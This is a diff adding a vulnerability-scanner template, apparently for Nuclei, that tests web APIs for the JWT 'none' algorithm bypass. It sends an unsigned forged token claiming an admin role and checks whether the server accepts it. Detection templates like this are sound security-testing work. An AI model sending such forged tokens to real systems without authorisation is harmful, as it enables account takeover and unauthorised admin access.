@@ -1,0 +1,36 @@
+id: jwt-none-alg
+
+info:
+  name: JWT None Algorithm Bypass
+  author: J0stif
+  severity: critical
+  description: |
+    Detects JWT tokens accepted with algorithm set to "none",
+    allowing attackers to forge tokens without a valid signature.
+  tags: jwt,auth,bypass,bug-bounty
+  reference:
+    - https://portswigger.net/web-security/jwt
+
+http:
+  - raw:
+      - |
+        GET /api/user/profile HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiIxMjM0NTY3ODkwIiwicm9sZSI6ImFkbWluIiwiaWF0IjoxNTE2MjM5MDIyfQ.
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        words:
+          - "admin"
+          - "role"
+          - "user"
+        condition: or
+      - type: word
+        words:
+          - "invalid token"
+          - "unauthorized"
+        negative: true
